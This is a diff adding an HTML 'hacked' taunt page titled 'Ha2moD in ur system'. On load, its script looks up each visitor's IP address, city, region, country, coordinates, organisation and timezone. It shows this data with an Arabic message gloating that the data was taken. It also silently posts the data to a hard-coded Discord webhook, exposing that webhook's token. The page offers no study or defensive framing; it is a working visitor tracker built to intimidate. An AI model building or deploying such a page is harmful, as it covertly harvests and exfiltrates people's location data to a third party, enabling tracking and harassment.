@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Ha2moD in ur system</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+body {
+    margin:0;
+    padding:0;
+    background:#fff; /* خلفية بيضاء */
+    color:#000; /* النص أسود */
+    font-family:'JetBrains Mono', monospace;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    min-height:100vh;
+    overflow:hidden;
+}
+
+/* شاشة البداية */
+.loading-screen {
+    position:fixed;
+    inset:0;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    background:#fff;
+    z-index:100;
+}
+.loading-gif {
+    max-width:300px;
+}
+.loading-gif img {
+    width:100%;
+    border-radius:10px;
+}
+.loading-text {
+    margin-top:20px;
+    font-family:'Orbitron', sans-serif;
+    font-size:2.2rem;
+    color:#000;
+    border-right:3px solid #000;
+    white-space:nowrap;
+    overflow:hidden;
+    width:0;
+    animation: typing 3s steps(25,end) forwards, blink 0.7s infinite;
+}
+@keyframes typing {
+    from { width:0 }
+    to { width: 20ch }
+}
+@keyframes blink {
+    50% { border-color: transparent }
+}
+
+/* المحتوى */
+.main-content {
+    display:none;
+    flex-direction:column;
+    align-items:center;
+    padding:20px;
+    width:100%;
+}
+.gif-container {
+    width:100%;
+    max-width:600px;
+    margin:20px 0;
+}
+.gif-container img {
+    width:100%;
+    /* الشكل مأكول من الزوايا */
+    clip-path: polygon(
+        10% 0%, 90% 0%, 100% 10%, 100% 90%, 
+        90% 100%, 10% 100%, 0% 90%, 0% 10%
+    );
+    border:2px solid #000; /* الحواف */
+}
+.hacked-text {
+    font-family:'Orbitron', sans-serif;
+    font-size:2rem;
+    margin:10px 0 30px 0;
+    text-align:center;
+    color:#000;
+}
+.info {
+    margin-top:15px;
+    background:#fff;
+    padding:20px;
+    border-radius:10px;
+    width:90%;
+    max-width:500px;
+    font-size:15px;
+    line-height:1.7;
+    border:1px solid #000;
+    color:#000;
+}
+.info span {display:block;margin:6px 0;}
+
+/* رابط الديسكورد */
+.discord-link {
+    margin-top:20px;
+    font-family:'Orbitron', sans-serif;
+    font-size:1.1rem;
+}
+.discord-link a {
+    color:#000;
+    text-decoration:none;
+    font-weight:bold;
+}
+.discord-link a:hover {
+    text-decoration:underline;
+}
+
+/* الفوتر */
+.footer {
+    margin-top:30px;
+    color:#000;
+    font-size:1rem;
+    font-family:'Orbitron', sans-serif;
+}
+</style>
+</head>
+<body>
+
+<!-- شاشة البداية -->
+<div class="loading-screen" id="loadingScreen">
+    <div class="loading-gif">
+        <img src="https://i.pinimg.com/originals/bd/10/d0/bd10d0df2cd78090f66ee6ccb39df735.gif" alt="GIF">
+    </div>
+    <div class="loading-text">Ha2moD in ur system...</div>
+</div>
+
+<!-- المحتوى -->
+<div class="main-content" id="mainContent">
+    <div class="gif-container">
+        <img src="https://i.pinimg.com/originals/bd/10/d0/bd10d0df2cd78090f66ee6ccb39df735.gif" alt="GIF">
+    </div>
+
+    <!-- النص تحت الجي آي إف -->
+    <div class="hacked-text"> تم سحب ايبيك وكل ما يخصك هههه والله ونتفناك والله  </div>
+
+    <div class="info" id="ip-info">
+        <span><strong>IP:</strong> loading...</span>
+        <span><strong>City:</strong> loading...</span>
+        <span><strong>Region:</strong> loading...</span>
+        <span><strong>Country:</strong> loading...</span>
+        <span><strong>Location:</strong> loading...</span>
+        <span><strong>Organization:</strong> loading...</span>
+        <span><strong>Timezone:</strong> loading...</span>
+    </div>
+
+    <!-- رابط الديسكورد -->
+    <div class="https://discord.gg/frn">
+        https://discord.gg/frn: <a href="hamd system" target="_blank">Click Here</a>
+    </div>
+
+    <!-- الفوتر -->
+    <div class="footer">Ha2moD Network</div>
+</div>
+
+<audio autoplay loop>
+    <source src="https://cdn.discordapp.com/attachments/1422243248218312805/1492168075057827970/ssstik.io_ssm.r29_1774444235203.mp3?ex=69da5950&is=69d907d0&hm=67ef81ea198eae2f865189776d343d2a60501f573da384cb1305ee379aac68a7&" type="audio/mpeg">
+</audio>
+
+<script>
+// عرض شاشة البداية ثم إخفاؤها وجلب المحتوى
+window.addEventListener('load', function() {
+    setTimeout(()=>{
+        document.getElementById('loadingScreen').style.display = 'none';
+        document.getElementById('mainContent').style.display = 'flex';
+    },4000);
+});
+
+// جلب معلومات IP + إرسال للويب هوك
+fetch('https://ipinfo.io/json')
+.then(res=>res.json())
+.then(data=>{
+    const {ip, city, region, country, loc, org, timezone} = data;
+    const infoDiv = document.getElementById('ip-info');
+    infoDiv.innerHTML = `
+        <span><strong>IP:</strong> ${ip}</span>
+        <span><strong>City:</strong> ${city}</span>
+        <span><strong>Region:</strong> ${region}</span>
+        <span><strong>Country:</strong> ${country}</span>
+        <span><strong>Location:</strong> ${loc}</span>
+        <span><strong>Organization:</strong> ${org}</span>
+        <span><strong>Timezone:</strong> ${timezone}</span>`;
+
+    const webhookUrl = "https://discord.com/api/webhooks/1492168273062662285/vs24r93gA28gt0CoxVXM-8tbJKrVDoBsR4cV5nOU_1V5unmMdRAl1y2dKyixq4b33Q_w";
+    const dateTime = new Date().toLocaleString();
+    fetch(webhookUrl, {
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({
+            content: `New Visitor:\nIP: ${ip}\nCity: ${city}\nRegion: ${region}\nCountry: ${country}\nLocation: ${loc}\nOrg: ${org}\nTimezone: ${timezone}\nDateTime: ${dateTime}`
+        })
+    });
+});
+</script>
+
+</body>
+</html>
